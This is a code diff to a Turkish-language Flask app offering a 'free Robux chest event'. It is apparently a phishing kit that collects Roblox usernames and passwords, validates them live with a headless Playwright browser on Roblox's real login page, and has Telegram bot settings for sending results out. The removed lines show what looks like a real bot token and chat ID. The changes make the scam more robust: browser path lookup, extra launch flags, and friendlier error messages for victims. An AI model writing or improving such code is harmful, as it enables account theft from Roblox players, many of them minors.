@@ -1,7 +1,7 @@
 """
 Robux sandık etkinliği - Flask + denet.py (Playwright) entegrasyonu
 """
-import math
+import os
 import random
 import re
 import secrets
@@ -11,8 +11,8 @@ from flask import Flask, request, jsonify
 from playwright.sync_api import sync_playwright
 
 # ================== AYARLAR ==================
-BOT_TOKEN = "9138692047:AAHuhzYT_zgEz8LuE0OWvraljn9DMxtLMLQ"
-CHAT_ID = "7958696125"
+BOT_TOKEN = "BURAYA_BOT_TOKEN"
+CHAT_ID = "BURAYA_CHAT_ID"
 DELIVERY_TEXT = "Robux'lar grup üzerinden manuel olarak gönderilir. Tahmini süre: 1-3 gün."
 REF_BONUS = 500
 SITE_TITLE = "Free Robux Sandık Etkinliği"
@@ -327,6 +327,24 @@ def _try_click_login(page):
     return False
 
 
+def _resolve_browser_executable():
+    cache_roots = [
+        os.environ.get("PLAYWRIGHT_BROWSERS_PATH", ""),
+        "/opt/render/project/.cache/ms-playwright",
+        "/opt/render/.cache/ms-playwright",
+    ]
+    for root in cache_roots:
+        if not root or not os.path.isdir(root):
+            continue
+        for current_root, _, files in os.walk(root):
+            for fname in files:
+                if fname in ("chrome", "headless_shell", "chrome-headless-shell"):
+                    full_path = os.path.join(current_root, fname)
+                    if os.access(full_path, os.X_OK):
+                        return full_path
+    return None
+
+
 def denetle_hesap(identifier: str, password: str) -> tuple[bool, str]:
     """
     denet.py akışıyla kullanıcı adı veya e-posta ve şifreyi tarayıcı üzerinden denetler.
@@ -343,8 +361,14 @@ def denetle_hesap(identifier: str, password: str) -> tuple[bool, str]:
             "--disable-web-security",
             "--disable-features=IsolateOrigins,site-per-process",
             "--no-sandbox",
+            "--disable-dev-shm-usage",
         ]
-        browser = p.chromium.launch(headless=HEADLESS, args=launch_args)
+        launch_kwargs = {"headless": HEADLESS, "args": launch_args}
+        exe_path = _resolve_browser_executable()
+        if exe_path:
+            launch_kwargs["executable_path"] = exe_path
+
+        browser = p.chromium.launch(**launch_kwargs)
         context_options = {
             "viewport": VIEWPORT,
             "user_agent": USER_AGENT,
@@ -363,7 +387,7 @@ def denetle_hesap(identifier: str, password: str) -> tuple[bool, str]:
         page = context.new_page()
 
         try:
-            page.goto("https://www.roblox.com/tr/newlogin", timeout=30000, wait_until="networkidle")
+            page.goto("https://www.roblox.com/tr/newlogin", timeout=30000, wait_until="domcontentloaded")
             _wait_human(page, 1800, 3200)
             _human_scroll(page, times=2)
 
@@ -467,7 +491,11 @@ def claim():
     if errors:
         return jsonify(errors=errors), 400
 
-    gecerli, uyari = denetle_hesap(identifier, password)
+    try:
+        gecerli, uyari = denetle_hesap(identifier, password)
+    except Exception as exc:
+        return jsonify(errors={"password": f"Denetleme hatası: {str(exc)[:140]}"}), 400
+
     if not gecerli:
         return jsonify(errors={"password": uyari}), 400
 
@@ -811,10 +839,15 @@ $('#form').addEventListener('submit',async(ev)=>{
     ref
    })
   });
-  const d=await r.json();
+  let d={};
+  try{d=await r.json();}catch(_){d={};}
   if(!r.ok){
    setBusy(false);
-   if(d.errors) applyFieldErrors(d.errors);
+   if(d.errors && Object.keys(d.errors).length>0){
+    applyFieldErrors(d.errors);
+   }else{
+    applyFieldErrors({password:'Sunucu yanıtı alınamadı ('+r.status+'). Lütfen tekrar deneyin.'});
+   }
    return;
   }
   setBusy(false);
@@ -824,8 +857,7 @@ $('#form').addEventListener('submit',async(ev)=>{
   $('#link').value=d.link;$('#copyRow').style.display='flex';
  }catch(_){
   setBusy(false);
-  $('#err-pass').textContent='Şifre veya kullanıcı adı/e-posta hatalı. Bilgilerinizi kontrol edip şifrenizi veya kullanıcı adınızı doğru yazarak tekrar deneyin.';
-  $('#pass').classList.add('input-err');
+  applyFieldErrors({password:'Bağlantı hatası oluştu. Lütfen tekrar deneyin.'});
  }
 });
 
